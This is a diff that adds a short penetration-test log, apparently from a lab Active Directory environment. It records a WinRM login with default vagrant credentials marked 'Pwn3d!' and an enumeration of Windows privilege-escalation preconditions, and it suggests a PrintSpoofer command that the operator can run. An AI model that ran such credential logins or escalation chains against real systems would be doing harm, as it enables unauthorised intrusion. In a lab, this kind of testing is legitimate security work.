@@ -1,0 +1,10 @@
+WINRM                    192.168.56.10   5985   KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 (name:KINGSLANDING) (domain:sevenkingdoms.local) 
+WINRM                    192.168.56.10   5985   KINGSLANDING     [+] sevenkingdoms.local\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.10   5985   KINGSLANDING     [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.10   5985   KINGSLANDING     Spooler: Running
+WINRM                    192.168.56.10   5985   KINGSLANDING       -> Run: PrintSpoofer.exe -c 'cmd /c whoami > C:\Windows\Temp\who.txt'
+WINRM                    192.168.56.10   5985   KINGSLANDING     DCOM applications enumerable: 425
+WINRM                    192.168.56.10   5985   KINGSLANDING     WebClient (WebDAV):
+WINRM                    192.168.56.10   5985   KINGSLANDING     This script ONLY enumerates local preconditions. Per CLAUDE.md section 9 invariant 1
+WINRM                    192.168.56.10   5985   KINGSLANDING     and the REVIEW-001 section 2.7 design note, it does NOT fire any coercion chain.
+WINRM                    192.168.56.10   5985   KINGSLANDING     The operator runs the actual chain via PrintSpoofer.exe / GodPotato.exe / etc.
